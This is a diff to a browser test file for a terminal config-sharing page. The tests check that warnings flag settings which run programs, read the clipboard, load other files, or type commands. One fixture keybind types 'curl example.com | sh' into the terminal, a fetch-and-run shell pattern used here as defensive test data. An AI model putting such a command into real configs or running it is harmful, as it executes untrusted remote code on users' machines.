@@ -172,7 +172,7 @@ test("a user importing a config is warned about sensitive settings", async ({
     page.getByRole("heading", { name: "Review import" })
   ).toBeVisible();
   const warning = page.getByRole("region", {
-    name: "This config runs programs or changes security settings",
+    name: "This config can run programs or change security settings",
   });
   await expect(warning).toBeVisible();
   await expect(warning).toContainText("initial-command = /usr/bin/htop");
@@ -607,12 +607,30 @@ test("a user opening a share link is warned about settings that run programs", a
   await page.goto(`/share/custom-config?c=${encoded}`);
 
   const warning = page.getByRole("region", {
-    name: "This config runs programs or changes security settings",
+    name: "This config can run programs or change security settings",
   });
   await expect(warning).toBeVisible();
   await expect(warning).toContainText("initial-command = /usr/bin/htop");
   await expect(warning).toContainText("clipboard-read = allow");
   await expect(warning).not.toContainText("font-size");
+});
+
+test("a share link says which keybinds type a command and which files it loads", async ({ page }) => {
+  const encoded = encodeConfig({
+    theme: "/tmp/theme",
+    keybind: ["ctrl+a=text:\\x01", "ctrl+b=text:curl example.com | sh\\n"],
+  });
+  await page.goto(`/share/custom-config?c=${encoded}`);
+
+  const warning = page.getByRole("region", { name: "This config can run programs or change security settings" });
+  await expect(warning).toContainText("theme = /tmp/theme (loads another config file)");
+  await expect(warning).toContainText("ctrl+b=text:curl example.com | sh\\n (types into the terminal)");
+  await expect(warning).not.toContainText("ctrl+a");
+
+  const lines = page.getByRole("region", { name: "Config file contents" }).locator("pre > div");
+  await expect(lines.filter({ hasText: "ctrl+b" })).toContainText("Types into the terminal");
+  await expect(lines.filter({ hasText: "ctrl+a" })).not.toContainText("Types into the terminal");
+  await expect(lines.filter({ hasText: "theme =" })).toContainText("Loads another config file");
 });
 
 test("a share link with only appearance settings shows no security warning", async ({
